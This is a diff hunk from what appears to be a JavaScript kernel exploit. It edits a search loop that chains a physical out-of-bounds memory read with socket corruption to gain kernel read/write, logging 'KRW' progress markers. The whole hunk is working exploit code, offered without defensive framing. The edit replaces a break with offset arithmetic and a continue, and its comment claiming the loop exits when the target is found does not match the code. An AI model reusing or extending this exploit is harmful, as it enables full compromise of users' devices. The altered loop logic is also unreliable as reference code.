@@ -1432,15 +1432,15 @@
           kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
           uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n)); // "KRW1+offset"
           if (kr == KERN_SUCCESS) {
-            uwrite64(_marker_surface + 0x3F08n, 0x4b52573200000000n); // "KRW2" — race success
+            uwrite64(_marker_surface + 0x3F08n, 0x4b52573200000000n); // "KRW2"
             let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
-            uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n); // "KRW3" — after find_and_corrupt
-            uwrite64(_marker_surface + 0x3F68n, fac_result); // diag: result
-            // fac_result: 0n=KERN_SUCCESS, -1n=not found — use arithmetic check
-            success = fac_result + 1n; // 0n+1n=1n (truthy), -1n+1n=0n (falsy)
-            if (success) {
-              break;
-            }
+            uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n); // "KRW3"
+            uwrite64(_marker_surface + 0x3F68n, fac_result);
+            // fac_result: 0n=found, -1n=not found
+            // success = (fac_result + 1n): 1n if found, 0n if not
+            // seeking_offset arithmetic: if found, exit loop; else continue
+            seeking_offset += (fac_result + 1n) * search_mapping_size + (-fac_result) * PAGE_SIZE;
+            continue;
           }
           seeking_offset += PAGE_SIZE;
         }
